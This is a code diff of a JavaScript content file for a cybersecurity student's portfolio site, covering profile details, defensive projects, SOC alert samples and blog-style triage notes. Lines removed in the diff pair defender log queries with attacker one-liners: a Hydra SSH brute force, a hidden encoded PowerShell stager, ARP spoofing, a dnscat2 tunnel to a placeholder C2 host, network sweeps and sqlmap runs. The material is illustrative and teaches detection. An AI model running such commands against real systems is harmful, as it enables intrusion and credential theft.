@@ -1,444 +1,251 @@
+/**
+ * Centralized verified portfolio content for CYBERVERSE.
+ * All identity details, skills, projects, milestones, and links come strictly
+ * from Ebenezer Paul G's verified portfolio history.
+ */
+
 export const PROFILE = {
-  name: 'Ebenezer Paul G',
+  brand: 'CYBERVERSE',
+  brandSubtitle: 'Explore the Mind Behind the Defense',
+  name: 'EBENEZER PAUL',
+  fullName: 'Ebenezer Paul G',
   handle: 'ebenezerpaul10',
-  headline: 'Cybersecurity Student & Aspiring Security Analyst',
+  heroHeadline: 'DEFENDING DIGITAL FRONTIERS.',
+  heroTagline: 'Analyzing Attack Vectors. Building Resilient Systems.',
+  heroIntro:
+    "I'm a cybersecurity student and defensive security enthusiast focused on network forensics, traffic anomaly detection, Linux hardening and secure software development.",
   institution: 'Karunya Institute of Technology and Sciences',
-  location: 'Singanallur, Coimbatore',
-  timezone: 'IST (Asia/Kolkata · UTC+5:30)',
-  osPrimary: 'Kali Linux (Hyprland Wayland)',
-  osSecondary: 'Windows (Dual-Boot)',
+  location: 'Singanallur, Coimbatore (IST)',
+  osSetup: 'Kali Linux (Hyprland Wayland) + Windows Dual-Boot',
+  availability: 'Open to Cybersecurity Internships & Entry-Level SOC Roles',
   email: 'ebenezerpaul787@gmail.com',
+  phone: '+91 79045 09223',
+  phoneHref: 'tel:+917904509223',
+  whatsappHref: 'https://wa.me/917904509223?text=Hi%20Ebenezer,%20saw%20your%20CYBERVERSE%20portfolio!',
   github: 'https://github.com/ebenezerpaul10',
   linkedin: 'https://www.linkedin.com/in/ebenezer-paul-dev',
   resumeUrl: './assets/Ebenezer_Paul_G_Resume.pdf',
-  availability: 'Available for Internships & Security Analyst Roles',
 };
+
+export const ABOUT_PILLARS = [
+  {
+    code: 'PILLAR 01 // HARDENING',
+    title: 'Defensive Security & Hardening',
+    description:
+      'Dedicated to applying defense-in-depth principles, CIS security baselines, UFW/iptables egress hygiene, and system hardening across Linux and Windows environments.',
+  },
+  {
+    code: 'PILLAR 02 // TELEMETRY',
+    title: 'Network & Traffic Forensics',
+    description:
+      'Dissecting packet captures, inspecting TCP/IP flows, spotting periodic C2/DNS anomalies with Wireshark and tshark, and building automated Scapy inspection scripts.',
+  },
+  {
+    code: 'PILLAR 03 // TOOLING',
+    title: 'Secure Software & Scripting',
+    description:
+      'Writing clean, maintainable security utilities in Python and Bash while applying OWASP Top-10 defensive verification and authenticated cryptography.',
+  },
+];
+
+export const SKILL_ORBITS = [
+  {
+    id: 'security',
+    label: 'Security & Analysis',
+    colorHex: '#00f0ff',
+    colorInt: 0x00f0ff,
+    radius: 3.15,
+    tiltX: 0.44,
+    tiltZ: 0.18,
+    speed: 0.24,
+    skills: [
+      { name: 'Wireshark', role: 'Deep packet inspection, protocol hierarchy & stream carving' },
+      { name: 'Nmap', role: 'Network discovery, port scanning & NSE fingerprinting' },
+      { name: 'OWASP Top 10', role: 'Broken access control, auth & input-validation security checks' },
+      { name: 'Sysmon / ELK', role: 'Process/network event logging & centralized SIEM triage' },
+      { name: 'MITRE ATT&CK', role: 'Mapping attacker behaviors to adversarial techniques' },
+    ],
+  },
+  {
+    id: 'systems',
+    label: 'Systems & Environments',
+    colorHex: '#3b82f6',
+    colorInt: 0x3b82f6,
+    radius: 4.45,
+    tiltX: -0.38,
+    tiltZ: -0.28,
+    speed: -0.17,
+    skills: [
+      { name: 'Linux', role: 'Daily-driver defensive operations & kernel/process telemetry' },
+      { name: 'Debian / Arch / Ubuntu', role: 'Multi-distro server configuration, Kali Hyprland & hygiene' },
+      { name: 'iptables / UFW', role: 'Host firewall rule engineering & strict egress filtering' },
+      { name: 'CIS Benchmarks', role: 'Automated baseline auditing for SSH, ports & permissions' },
+      { name: 'Docker', role: 'Isolated lab containers & reproducible security benches' },
+      { name: 'Windows Server Auditing', role: 'Event ID 4624/4625/4688 analysis & host logging' },
+    ],
+  },
+  {
+    id: 'development',
+    label: 'Development & Scripting',
+    colorHex: '#8b5cf6',
+    colorInt: 0x8b5cf6,
+    radius: 5.75,
+    tiltX: 0.24,
+    tiltZ: -0.46,
+    speed: 0.13,
+    skills: [
+      { name: 'Python', role: 'Security automation scripts, parsers & custom analyzers' },
+      { name: 'Scapy', role: 'Programmatic packet sniffing, dissection & anomaly detection' },
+      { name: 'Bash', role: 'CLI pipelines, system audit automation & dotfile provisioning' },
+      { name: 'AES-256', role: 'Authenticated symmetric encryption with AES-GCM-256' },
+      { name: 'PBKDF2', role: 'Key derivation hardening for client-side file vaults' },
+      { name: 'Git / GitHub', role: 'Version-controlled workflows & reproducible lab docs' },
+      { name: 'C / C++ Basics', role: 'Memory layout, pointers & low-level systems foundations' },
+    ],
+  },
+];
+
+export const PROJECT_WORLDS = [
+  {
+    id: 'packetpulse',
+    num: '01',
+    code: 'PROJECT 01 // NETWORK FORENSICS',
+    title: 'PACKETPULSE',
+    subtitle: 'Real-Time Network Sentinel',
+    theme: 'Network forensics and traffic monitoring',
+    accentHex: '#00f0ff',
+    description:
+      'A lightweight network traffic analyzer built with Python and Scapy that flags suspicious port scans, ARP spoofing attempts, and unusual broadcast volume in local subnets.',
+    highlights: [
+      'Captures and inspects live local subnet frames using Python and Scapy.',
+      'Detects sequential SYN port sweep spikes and ARP cache poisoning bursts.',
+      'Surfaces anomalous host-to-host flows and PCAP conversation summaries cleanly.',
+    ],
+    stack: ['Python', 'Scapy', 'PCAP', 'Network Forensics', 'tshark'],
+    command: 'python3 packetpulse.py --iface wlan0 --detect syn-scan,arp-spoof',
+    githubUrl: 'https://github.com/ebenezerpaul10',
+  },
+  {
+    id: 'syshardener',
+    num: '02',
+    code: 'PROJECT 02 // LINUX INFRASTRUCTURE DEFENSE',
+    title: 'SYSHARDENER',
+    subtitle: 'Linux Security Baseline Auditor',
+    theme: 'Linux infrastructure defense',
+    accentHex: '#3b82f6',
+    description:
+      'Automated audit script checking CIS benchmarks, open ports, SSH configurations, user permission hygiene, and world-writable directories with actionable markdown reports.',
+    highlights: [
+      'Validates /etc/ssh/sshd_config directives including PermitRootLogin and key policies.',
+      'Audits listening sockets, UFW/iptables posture, SUID binaries, and file permissions.',
+      'Generates prioritized markdown hardening reports mapped to CIS controls.',
+    ],
+    stack: ['Linux', 'Bash', 'CIS Benchmarks', 'UFW / iptables', 'SSH Hardening'],
+    command: 'sudo ./syshardener.sh --profile cis-level1 --report audit-baseline.md',
+    githubUrl: 'https://github.com/ebenezerpaul10',
+  },
+  {
+    id: 'cipherlock',
+    num: '03',
+    code: 'PROJECT 03 // CRYPTOGRAPHY & SECURE STORAGE',
+    title: 'CIPHERLOCK',
+    subtitle: 'Zero-Knowledge AES-256 Vault',
+    theme: 'Cryptography and secure storage',
+    accentHex: '#8b5cf6',
+    description:
+      'Cross-platform CLI tool for client-side authenticated file encryption using PBKDF2 key derivation and AES-GCM-256, ensuring cryptographic confidentiality and tamper detection.',
+    highlights: [
+      'Derives high-entropy keys from user passphrases via salted PBKDF2.',
+      'Performs authenticated encryption with AES-256-GCM to verify integrity on decryption.',
+      'Maintains a zero-knowledge local CLI workflow with clear error handling on tampered blobs.',
+    ],
+    stack: ['Python', 'Cryptography', 'AES-256 GCM', 'PBKDF2', 'CLI Vault'],
+    command: 'python3 cipherlock.py encrypt --in artifact.bin --out artifact.clk --kdf pbkdf2',
+    githubUrl: 'https://github.com/ebenezerpaul10',
+  },
+  {
+    id: 'threathunt',
+    num: '04',
+    code: 'PROJECT 04 // SOC OPERATIONS & THREAT DETECTION',
+    title: 'THREATHUNT',
+    subtitle: 'SOC Analysis & Log Telemetry Lab',
+    theme: 'SOC operations and threat detection',
+    accentHex: '#00f0ff',
+    description:
+      'Hands-on detection engineering lab analyzing Sysmon, auth.log, and Windows Event IDs to detect brute force, lateral movement, and privilege escalation techniques.',
+    highlights: [
+      'Correlates Windows Event IDs 4624/4625/4688 and Sysmon Event IDs 1 & 3.',
+      'Separates automated SSH brute-force noise from true credential compromise pivots.',
+      'Maps confirmed host and network telemetry directly to MITRE ATT&CK L1 triage runbooks.',
+    ],
+    stack: ['Splunk / ELK', 'Sysmon', 'Wazuh', 'MITRE ATT&CK', 'Threat Hunting'],
+    command: 'index=security (EventCode=4625 OR EventCode=4624) | stats count by src_ip',
+    githubUrl: 'https://github.com/ebenezerpaul10',
+  },
+];
+
+export const JOURNEY_MILESTONES = [
+  {
+    step: 'NODE 01',
+    tag: 'FOUNDATION // COIMBATORE',
+    title: 'B.Tech in Cybersecurity — Karunya Institute',
+    meta: 'Karunya Institute of Technology and Sciences',
+    description:
+      'Building core grounding in computer networks, operating system internals, defensive architecture, and security operations.',
+  },
+  {
+    step: 'NODE 02',
+    tag: 'PACKET & LOG LABS',
+    title: 'SOC Detection & PCAP Threat Hunting',
+    meta: 'Wireshark · tshark · Splunk / ELK · Sysmon · Wazuh',
+    description:
+      'Running self-hosted lab triage on Linux auth.log and Windows Sysmon streams while analyzing DNS jitter and scan patterns in packet captures.',
+  },
+  {
+    step: 'NODE 03',
+    tag: 'DEFENSIVE ENGINEERING',
+    title: 'Built PacketPulse, SysHardener, CipherLock & ThreatHunt',
+    meta: 'Python · Scapy · Bash · AES-256 · CIS Benchmarks',
+    description:
+      'Created hands-on CLI tools and detection labs spanning subnet anomaly sensing, Linux baseline audits, authenticated file vaults, and SIEM runbooks.',
+  },
+  {
+    step: 'NODE 04',
+    tag: 'PRESENT // DUAL-OS STATION',
+    title: 'Kali Linux (Hyprland) + Windows Lab & Internship Readiness',
+    meta: 'Available for Cybersecurity Internships & L1 SOC Roles',
+    description:
+      'Operating a keyboard-driven Wayland dual-boot environment for offensive/defensive validation while actively seeking cybersecurity internships and SOC opportunities.',
+  },
+];
 
 export const SOC_EVENTS = [
   {
     sev: 'HIGH',
-    cls: 'high',
     mitre: 'T1059.001',
     source: 'SYSMON-01',
-    msg: 'powershell.exe -EncodedCommand JABz...',
-    time: '00:14s',
-    verdict:
-      'TRUE POSITIVE ESCALATION [MITRE T1059.001]: Decode Base64 payload, correlate parent process (winword/cmd), inspect Sysmon Event ID 3 outbound socket, and isolate endpoint if C2 confirmed.',
+    msg: 'powershell.exe -EncodedCommand JABz... spawned from cmd.exe',
+    verdict: 'Escalate: Decode Base64 stager, inspect Sysmon Event ID 3 socket, isolate endpoint.',
   },
   {
     sev: 'MED',
-    cls: 'med',
     mitre: 'T1110.001',
     source: 'AUTH.LOG',
-    msg: '48 failed sshd attempts from 185.220.101.x -> Accepted publickey?',
-    time: '00:29s',
-    verdict:
-      'TRIAGE PIVOT [MITRE T1110.001]: Automated scanner noise if zero Event 4624/Accepted follows. Escalate immediately if single success appears from same ASN within +/-15m.',
-  },
-  {
-    sev: 'MED',
-    cls: 'med',
-    mitre: 'T1046',
-    source: 'SURICATA',
-    msg: 'ET SCAN: Sequential SYN sweep across top 100 ports (-sS -T4)',
-    time: '00:41s',
-    verdict:
-      'RECON DETECTED [MITRE T1046]: Correlate source IP against authorized vulnerability scan schedule; block at UFW/perimeter if external.',
+    msg: '48 failed sshd attempts from 185.220.101.x -> monitoring ASN pivot',
+    verdict: 'Pivot: Check +/-15m window for Event 4624 / Accepted key before firewall block.',
   },
   {
     sev: 'HIGH',
-    cls: 'high',
     mitre: 'T1071.004',
-    source: 'TSHARK-DNS',
-    msg: '60s +/-2s periodic TXT queries to high-entropy hex subdomain',
-    time: '00:58s',
-    verdict:
-      'C2 BEACONING SUSPECT [MITRE T1071.004]: Regular inter-arrival jitter + base32/hex subdomain entropy indicates DNS tunneling. Extract full PCAP conversation and check host process.',
+    source: 'PACKETPULSE',
+    msg: '60s periodic DNS TXT beacon + sequential SYN sweep detected',
+    verdict: 'Isolate: Extract querying host via Scapy/tshark conversation table and trace parent PID.',
   },
   {
     sev: 'LOW',
-    cls: 'low',
     mitre: 'CIS-5.2',
-    source: 'WAZUH-FIM',
-    msg: '/etc/ssh/sshd_config checksum verified (PermitRootLogin no)',
-    time: '01:12s',
-    verdict:
-      'BASELINE HEALTHY [CIS-5.2]: Linux hardening control intact. No unauthorized privilege escalation or persistence modification detected.',
+    source: 'SYSHARDENER',
+    msg: '/etc/ssh/sshd_config verified (PermitRootLogin no, UFW active)',
+    verdict: 'Baseline Healthy: CIS benchmark control intact; zero unauthorized drift.',
   },
 ];
-
-export const DOMAINS_DETAIL = [
-  {
-    code: 'DOMAIN 01 // BLUE TEAM OPS',
-    title: 'SOC & Threat Monitoring',
-    accent: '#34d399',
-    summary:
-      'Ingesting Linux auth logs and Windows Sysmon telemetry into Wazuh and Splunk to separate noisy scanner traffic from genuine credential compromise and persistence.',
-    defenderLabel: 'WHAT THE ANALYST DETECTS (SIEM / SYSMON)',
-    defenderTrace:
-      'index=security (EventCode=4625 OR EventCode=4624)\n| stats count(eval(EventCode=4625)) as fails, count(eval(EventCode=4624)) as ok by src_ip\n| where fails > 20 AND ok > 0\n// Pivot -> Sysmon Event ID 1 (ProcessCreate) + ID 3 (NetworkConnect)',
-    attackerLabel: 'WHAT THE ATTACKER EXECUTES',
-    attackerTrace:
-      '$ hydra -L users.txt -P rockyou.txt ssh://10.10.10.42 -t 4\n$ powershell.exe -NoP -NonI -W Hidden -Enc <base64_stager>',
-    signals: [
-      'Windows Event IDs 4624 / 4625 / 4688 & Sysmon 1 / 3 correlation',
-      'MITRE ATT&CK technique tagging & L1 containment runbooks',
-      'SSH auth.log burst vs. successful ASN login pivots',
-    ],
-    tools: ['Wazuh', 'Splunk', 'Sysmon', 'Suricata', 'Linux Logs'],
-  },
-  {
-    code: 'DOMAIN 02 // PACKET WIRE',
-    title: 'Network & Wi-Fi Security',
-    accent: '#6ee7b7',
-    summary:
-      'Inspecting raw PCAPs and live wire traffic to expose DNS tunneling entropy, periodic C2 callbacks, ARP spoofing bursts, and strict firewall posture.',
-    defenderLabel: 'WHAT THE ANALYST DETECTS (TSHARK / SURICATA)',
-    defenderTrace:
-      '$ tshark -r capture.pcap -Y "dns.flags.response == 0" -T fields -e frame.time_relative -e ip.src -e dns.qry.name\n$ tshark -r capture.pcap -q -z conv,ip | head -n 20\n// Flag: periodic 60s +/- jitter + high-entropy subdomain labels',
-    attackerLabel: 'WHAT THE ATTACKER EXECUTES',
-    attackerTrace:
-      '$ arpspoof -i wlan0 -t 192.168.1.10 192.168.1.1\n$ dnscat2 --dns server=c2.attacker.tld --secret=key',
-    signals: [
-      'Protocol hierarchy & endpoint conversation baselining',
-      'DNS inter-arrival beacon interval & TXT ratio analysis',
-      'UFW / iptables strict egress and service isolation',
-    ],
-    tools: ['Wireshark', 'tshark', 'Tcpdump', 'Suricata', 'Snort'],
-  },
-  {
-    code: 'DOMAIN 03 // EXPOSURE AUDIT',
-    title: 'VAPT & Enumeration',
-    accent: '#94a3b8',
-    summary:
-      'Controlled host discovery, service fingerprinting, and vulnerability validation in isolated lab targets — mapping every probe directly to IDS log signatures.',
-    defenderLabel: 'WHAT THE ANALYST DETECTS (IDS / FIREWALL LOGS)',
-    defenderTrace:
-      '$ tail -f /var/log/suricata/fast.log | grep -i "SCAN"\n[Alert] ET SCAN Nmap Scripting Engine User-Agent Detected\n[Alert] ET SCAN Potential SSH Scan OUTBOUND',
-    attackerLabel: 'WHAT THE ATTACKER EXECUTES',
-    attackerTrace:
-      '$ nmap -sS -sV -sC -Pn --top-ports 100 10.10.10.0/24\n$ masscan -p1-65535 10.10.10.0/24 --rate=1000',
-    signals: [
-      'TCP half-open SYN state & NSE script fingerprint recognition',
-      'Banner grabbing & misconfigured service exposure remediation',
-      'Bridging pentest enumeration directly to Sigma/Snort rules',
-    ],
-    tools: ['Nmap', 'Masscan', 'Netcat', 'Metasploit', 'Hydra'],
-  },
-  {
-    code: 'DOMAIN 04 // INCIDENT RESPONSE',
-    title: 'DFIR & Memory Forensics',
-    accent: '#6ee7b7',
-    summary:
-      'Reconstructing incident timelines from volatile RAM dumps, disk artifacts, and packet streams to uncover injected processes and lateral movement.',
-    defenderLabel: 'WHAT THE ANALYST DETECTS (VOLATILITY / AUTOPSY)',
-    defenderTrace:
-      '$ vol -f memdump.raw windows.pstree\n$ vol -f memdump.raw windows.malfind\n$ vol -f memdump.raw windows.netscan\n// Isolate hollow processes, RWX regions & unbacked sockets',
-    attackerLabel: 'WHAT THE ATTACKER EXECUTES',
-    attackerTrace:
-      '// Reflective DLL injection into svchost.exe\n// Clearing Security.evtx -> leaves Event ID 1102 audit trail',
-    signals: [
-      'Volatile process tree, DLL & handle anomaly hunting',
-      'Disk timeline artifact recovery & persistence carving',
-      'Structured IOC extraction scripts in Python',
-    ],
-    tools: ['Volatility', 'Autopsy', 'tshark', 'Python'],
-  },
-  {
-    code: 'DOMAIN 05 // WEB APPSEC',
-    title: 'Application Security',
-    accent: '#34d399',
-    summary:
-      'Intercepting HTTP(S) traffic, replaying session/JWT flows, fuzzing endpoints, and validating OWASP Top-10 flaws with secure code fixes.',
-    defenderLabel: 'WHAT THE ANALYST DETECTS (WAF / APP LOGS)',
-    defenderTrace:
-      '// Burp / WAF anomaly signatures:\n401/403 spike -> sequential /api/v1/users/{id} IDOR probe\nSQLi payload attempt -> enforce parameterized prepared statements',
-    attackerLabel: 'WHAT THE ATTACKER EXECUTES',
-    attackerTrace:
-      '$ ffuf -u https://target.lab/FUZZ -w common.txt -mc 200,403\n$ sqlmap -u "https://target.lab/item?id=4" --batch --dbs',
-    signals: [
-      'IDOR, broken auth & JWT/session tampering verification',
-      'Targeted endpoint & parameter fuzzing workflows',
-      'Input validation & parameterized-query remediation',
-    ],
-    tools: ['Burp Suite', 'FFUF', 'Gobuster', 'SQLMap', 'JavaScript'],
-  },
-];
-
-export const LAB_PROJECTS = [
-  {
-    id: 'soc-siem-triage',
-    num: '01',
-    title: 'SOC SIEM Alert Triage & Detection Lab',
-    category: 'SOC / Blue Team',
-    year: '2026',
-    pipeline: ['Linux Auth + Sysmon', 'Wazuh / Splunk', 'Correlation Rules', 'L1 Incident Notes'],
-    metric: 'MITRE T1059 / T1110',
-    problem:
-      'High-volume scanner noise buries encoded PowerShell execution and real SSH brute-force pivots inside enterprise logs.',
-    approach:
-      'Ingested Linux auth.log and Windows Sysmon (IDs 1, 3) into Wazuh/Splunk, writing correlation rules linking 4625/4624 windows to child processes.',
-    result: '4+ MITRE ATT&CK L1 detection rules & containment runbooks validated in lab.',
-    githubUrl: 'https://github.com/ebenezerpaul10',
-    writeupId: 'soc-triage-playbook',
-    summary:
-      'Simulated enterprise detection pipeline ingesting Linux auth logs and Windows Sysmon events into Wazuh/Splunk to surface brute-force bursts, encoded PowerShell, and persistence attempts.',
-    highlights: [
-      'Authored custom correlation rules to separate benign admin noise from credential-stuffing spikes.',
-      'Built repeatable L1 triage checklists mapping raw event IDs (4625, 4688, Sysmon 1/3) to MITRE ATT&CK techniques.',
-      'Practiced end-to-end incident notes: scope, timeline, IOCs, and containment steps.',
-    ],
-    stack: ['Wazuh', 'Splunk', 'Sysmon', 'Suricata', 'Linux Logs'],
-  },
-  {
-    id: 'pcap-threat-hunt',
-    num: '02',
-    title: 'PCAP Threat Hunting & Traffic Forensics',
-    category: 'Network & DFIR',
-    year: '2026',
-    pipeline: ['Raw PCAP Capture', 'tshark / Wireshark', 'Entropy & Jitter', 'IOC Timeline'],
-    metric: 'DNS C2 + ARP Hunt',
-    problem:
-      'Low-and-slow DNS tunneling beacons and local ARP spoofing bursts blend effortlessly into multi-host capture traffic.',
-    approach:
-      'Combined Wireshark display filters with automated tshark frequency pipelines and Python scripts to isolate 60s jitter beacons and hex subdomains.',
-    result: 'Under-30s scripted extraction of anomalous queried base domains & HTTP/SMB payloads.',
-    githubUrl: 'https://github.com/ebenezerpaul10',
-    writeupId: 'dns-beaconing-pcap',
-    summary:
-      'Deep packet capture investigation workflow isolating anomalous DNS query entropy, periodic C2 beaconing intervals, and unencrypted credential leaks across multi-host captures.',
-    highlights: [
-      'Used Wireshark display filters and tshark CLI pipelines to extract suspicious HTTP payloads and SMB transfers.',
-      'Reconstructed attacker lateral movement timelines from SYN/ACK handshake anomalies and ARP spoofing bursts.',
-      'Automated quick IOC summary extraction with Python & Tcpdump.',
-    ],
-    stack: ['Wireshark', 'tshark', 'Tcpdump', 'Python', 'Netcat'],
-  },
-  {
-    id: 'owasp-appsec-recon',
-    num: '03',
-    title: 'OWASP Top-10 Web Recon & Interception Lab',
-    category: 'AppSec / Offensive',
-    year: '2026',
-    pipeline: ['Gobuster / FFUF', 'Burp Repeater', 'Auth / IDOR / SQLi', 'Patch Verification'],
-    metric: 'OWASP Top-10 Audits',
-    problem:
-      'Broken object-level authorization (IDOR), weak JWT validation, and SQL injection vectors expose sensitive API routes.',
-    approach:
-      'Enumerated endpoints with Gobuster/FFUF before replaying mutated auth headers and payloads via Burp Repeater and verifying parameterized fixes.',
-    result: 'Reproducible PoC verification checklists mapped directly to server-side patches.',
-    githubUrl: 'https://github.com/ebenezerpaul10',
-    writeupId: 'nmap-firewall-logs',
-    summary:
-      'Hands-on web security assessment environment focused on request tampering, broken access control (IDOR), SQL injection verification, and directory enumeration.',
-    highlights: [
-      'Intercepted and replayed JWT/session requests in Burp Suite Repeater & Intruder.',
-      'Combined Gobuster and FFUF wordlists for endpoint discovery before manual parameter fuzzing.',
-      'Documented proof-of-concept steps paired with input-validation and parameterized-query fixes.',
-    ],
-    stack: ['Burp Suite', 'FFUF', 'Gobuster', 'SQLMap', 'JavaScript'],
-  },
-  {
-    id: 'kali-hyprland-workstation',
-    num: '04',
-    title: 'Hardened Kali Hyprland + Dual-Boot Setup',
-    category: 'System Hardening',
-    year: '2026',
-    pipeline: ['Kali Wayland (Hyprland)', 'Windows 11 Dual-Boot', 'UFW / SSH Hygiene', 'Dotfiles'],
-    metric: 'Dual-OS Isolation',
-    problem:
-      'Overlapping floating tools and mixed host environments slow live triage and risk contaminating target artifacts.',
-    approach:
-      'Engineered a Wayland Hyprland tiling environment cleanly partitioned alongside Windows 11 with UFW egress rules and automated Bash dotfiles.',
-    result: 'Zero-overlap 3-workspace triage layout separating PCAP, shell, and Windows Sysmon analysis.',
-    githubUrl: 'https://github.com/ebenezerpaul10',
-    writeupId: 'kali-hyprland-dualboot',
-    summary:
-      'Daily-driver dual-boot security workstation running Kali Linux under the Hyprland Wayland compositor alongside Windows, tuned for fast keyboard-driven analysis and clean OS isolation.',
-    highlights: [
-      'Configured tiled terminal workspaces for simultaneous packet capture, recon, and documentation.',
-      'Maintained strict firewall defaults, clean SSH key hygiene, and separated offensive/testing VMs.',
-      'Automated environment bootstrap and dotfiles with Bash & Git.',
-    ],
-    stack: ['Kali Linux', 'Hyprland', 'Windows Dual-Boot', 'Bash', 'Git'],
-  },
-];
-
-export const SKILL_GROUPS = [
-  {
-    category: 'Network & Recon',
-    items: [
-      { name: 'Nmap', role: 'Host discovery, service & NSE script scanning' },
-      { name: 'Wireshark', role: 'GUI deep packet inspection & stream carving' },
-      { name: 'tshark', role: 'Scriptable CLI PCAP filtering & field extraction' },
-      { name: 'Tcpdump', role: 'Lightweight raw traffic capture on Linux' },
-      { name: 'Netcat', role: 'TCP/UDP probing, banner grabbing & listeners' },
-      { name: 'Masscan', role: 'High-speed asynchronous port sweeps' },
-    ],
-  },
-  {
-    category: 'SOC, Blue Team & DFIR',
-    items: [
-      { name: 'Splunk', role: 'SPL log search, dashboards & alert correlation' },
-      { name: 'Wazuh', role: 'Host-based telemetry, FIM & SIEM alerting' },
-      { name: 'Suricata', role: 'Network IDS/IPS signature & EVE JSON logging' },
-      { name: 'Snort', role: 'Packet-level intrusion rules & traffic matching' },
-      { name: 'Sysmon', role: 'Granular Windows process & network telemetry' },
-      { name: 'Autopsy', role: 'Disk image artifact recovery & timeline analysis' },
-      { name: 'Volatility', role: 'RAM forensics, injected process & handle hunting' },
-    ],
-  },
-  {
-    category: 'Offensive & Web AppSec',
-    items: [
-      { name: 'Burp Suite', role: 'HTTP(S) proxy, Repeater & auth flow auditing' },
-      { name: 'Metasploit', role: 'Controlled vulnerability validation in lab targets' },
-      { name: 'Gobuster', role: 'Directory, vhost & DNS brute-force enumeration' },
-      { name: 'FFUF', role: 'Fast web parameter & endpoint fuzzing' },
-      { name: 'SQLMap', role: 'Automated SQL injection detection & verification' },
-      { name: 'Hydra', role: 'Authentication resilience & lockout testing' },
-      { name: 'John the Ripper', role: 'Password hash auditing & policy strength checks' },
-    ],
-  },
-  {
-    category: 'Systems & Scripting',
-    items: [
-      { name: 'Kali Linux (Hyprland)', role: 'Primary Wayland tiling security environment' },
-      { name: 'Windows', role: 'Dual-boot target testing & Sysmon/Event Log analysis' },
-      { name: 'Python', role: 'Security automation, socket tools & log parsers' },
-      { name: 'Bash', role: 'CLI pipelines, recon chaining & system hardening' },
-      { name: 'C / C++', role: 'Low-level systems & memory concepts' },
-      { name: 'JavaScript', role: 'Web mechanics, DOM security & frontend tooling' },
-      { name: 'Git', role: 'Version-controlled workflows & lab documentation' },
-    ],
-  },
-];
-
-export const CORE_DUMP_ENTRIES = [
-  {
-    id: 'dns-beaconing-pcap',
-    code: '0x01 // PCAP FORENSICS',
-    title: 'Anatomizing a Suspicious PCAP: DNS Beaconing vs Normal Traffic',
-    readTime: '3 MIN READ',
-    excerpt: 'How to spot periodic C2 callbacks and high-entropy subdomain tunneling inside noisy enterprise captures.',
-    content: [
-      'When triaging an unfamiliar packet capture, jumping straight into raw TCP payloads causes tunnel vision. Start from protocol hierarchy and endpoint conversations to establish baseline traffic.',
-      'Normal DNS traffic is bursty and tied to browser or OS service activity. Suspicious DNS tunneling or C2 beaconing reveals itself through consistent inter-arrival intervals (e.g., every 60s +/- jitter), unusually long hex/base32 subdomain labels, and high NXDOMAIN or TXT record ratios.',
-      'By piping tshark into quick frequency distributions, an analyst can isolate the top anomalous queried base domains in under 30 seconds before pivoting into host process telemetry.',
-    ],
-    commands: [
-      'tshark -r capture.pcap -Y "dns.flags.response == 0" -T fields -e frame.time_relative -e ip.src -e dns.qry.name',
-      'tshark -r capture.pcap -q -z conv,ip | head -n 20',
-    ],
-  },
-  {
-    id: 'soc-triage-playbook',
-    code: '0x02 // SOC PLAYBOOK',
-    title: 'L1 Alert Triage: Separating Brute-Force Noise from Compromise',
-    readTime: '4 MIN READ',
-    excerpt: 'A practical 4-step decision tree for turning noisy failed-login alerts into confident true-positive escalations.',
-    content: [
-      'Every internet-facing SSH or RDP port attracts automated scanners. A spike in Event ID 4625 or /var/log/auth.log failures alone is rarely a crisis — the pivot happens when failures immediately precede a single successful login (Event ID 4624 / Accepted password) from the same ASN or subnet.',
-      'Step 1: Verify source IP reputation and whether the target account is valid or disabled. Step 2: Check a +/-15 minute window for a successful auth or MFA prompt.',
-      'Step 3: Inspect child processes via Sysmon Event ID 1 (whoami, net user, encoded PowerShell) and outbound network connections (Sysmon Event ID 3). Step 4: Document timeline, isolate host if confirmed, and tune threshold rules.',
-    ],
-    commands: [
-      'index=security EventCode=4625 | stats count by src_ip, TargetUserName | where count > 20',
-      'grep -E "Failed|Accepted" /var/log/auth.log | tail -n 40',
-    ],
-  },
-  {
-    id: 'kali-hyprland-dualboot',
-    code: '0x03 // WORKSTATION',
-    title: 'Why I Run Kali Linux on Hyprland (With Windows Dual-Boot)',
-    readTime: '3 MIN READ',
-    excerpt: 'Organizing a keyboard-first Wayland tiling environment for packet analysis, recon, and dual-OS lab testing.',
-    content: [
-      'During live lab investigations, overlapping floating windows slow you down. Hyprland’s dynamic tiling lets me keep Wireshark or Burp Suite on workspace 1, multi-pane tmux/Nmap terminals on workspace 2, and markdown incident notes on workspace 3 with instant keybind switching.',
-      'Maintaining Windows on a separate dual-boot partition gives me hands-on familiarity with both sides of the enterprise landscape: Linux CLI tooling and native Windows Event Viewer, Sysmon telemetry, PowerShell behavior, and Registry artifacts.',
-    ],
-    commands: [
-      'hyprctl workspaces -j | jq ".[].name"',
-      'sudo ss -tunapl | grep LISTEN',
-    ],
-  },
-  {
-    id: 'nmap-firewall-logs',
-    code: '0x04 // RECON & DETECTION',
-    title: 'Nmap Scan Signatures: What Defenders Actually See in Logs',
-    readTime: '3 MIN READ',
-    excerpt: 'Connecting offensive enumeration flags (-sS, -sV, -T4) directly to Suricata/Snort alert triggers.',
-    content: [
-      'Learning offensive tools makes you a sharper Blue Team analyst. Running default Nmap -sV or -T4 scans against a Suricata-monitored segment immediately illuminates how fast sequential SYN packets across high ports trip ET SCAN signatures.',
-      'Understanding TCP half-open states, user-agent strings during NSE HTTP scripts, and timing templates bridges the gap between pentesting and SOC detection engineering.',
-    ],
-    commands: [
-      'nmap -sS -sV -Pn --top-ports 100 10.10.10.0/24',
-      'tail -f /var/log/suricata/fast.log | grep -i "SCAN"',
-    ],
-  },
-];
-
-export const EDUCATION_TIMELINE = [
-  {
-    period: 'PRESENT // COIMBATORE',
-    title: 'B.Tech in Cybersecurity',
-    org: 'Karunya Institute of Technology and Sciences',
-    detail:
-      'Studying network defense engineering, incident response methodologies, host hardening, and security operations.',
-  },
-  {
-    period: 'ONGOING // LAB TRACK',
-    title: 'SOC Detection, DFIR & Packet Hunting Bench',
-    org: 'Self-Hosted Wazuh · Splunk · Suricata · Volatility Lab',
-    detail:
-      'Building correlation rules for Sysmon Event IDs 1/3, triaging raw PCAP captures with tshark, and extracting volatile RAM indicators.',
-  },
-  {
-    period: 'DAILY STATION // DUAL-OS',
-    title: 'Kali Linux (Hyprland Wayland) + Windows 11',
-    org: 'Tiled Analyst Workstation & Enterprise Telemetry Target',
-    detail:
-      'Running isolated Wayland workspaces alongside native Windows Event Viewer and Sysmon telemetry validation.',
-  },
-];
-
-export const TRAINING_PLATFORMS = [
-  {
-    code: 'TRACK 01 // SOC LEVEL 1',
-    platform: 'TryHackMe',
-    focus: 'Pre-Security, SOC Level 1 & Digital Forensics',
-    status: 'ACTIVE LAB TRACK',
